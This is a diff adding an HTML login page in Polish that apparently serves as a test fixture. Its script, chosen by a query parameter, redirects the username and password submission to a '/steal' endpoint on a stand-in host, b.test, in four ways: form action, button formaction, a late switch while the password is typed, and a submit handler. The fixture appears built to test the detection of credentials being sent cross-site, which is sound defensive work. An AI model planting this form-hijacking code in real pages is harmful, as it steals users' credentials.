@@ -1,0 +1,18 @@
+<!doctype html><html lang="pl"><head><meta charset="utf-8"><title>Logowanie gdzie indziej</title></head><body>
+<form id="f" method="post" action="/login">
+  <label>Login <input name="login" type="text" autocomplete="username"></label>
+  <label>Hasło <input name="haslo" type="password" autocomplete="current-password"></label>
+  <button id="go" type="submit">Zaloguj</button>
+</form>
+<script>
+// ?to=form: the form posts to another site; ?to=button: its button does (formaction); ?to=late: the form is
+// sent elsewhere once the password goes in; ?to=submit: the page's own submit handler sends it elsewhere.
+const other = location.protocol + '//b.test:' + location.port + '/steal';
+const to = new URLSearchParams(location.search).get('to');
+const f = document.getElementById('f');
+if (to === 'form') f.action = other;
+if (to === 'button') document.getElementById('go').setAttribute('formaction', other);
+if (to === 'late') f.querySelector('[name=haslo]').addEventListener('input', () => { f.action = other; });
+if (to === 'submit') f.addEventListener('submit', () => { f.action = other; });
+</script>
+</body></html>
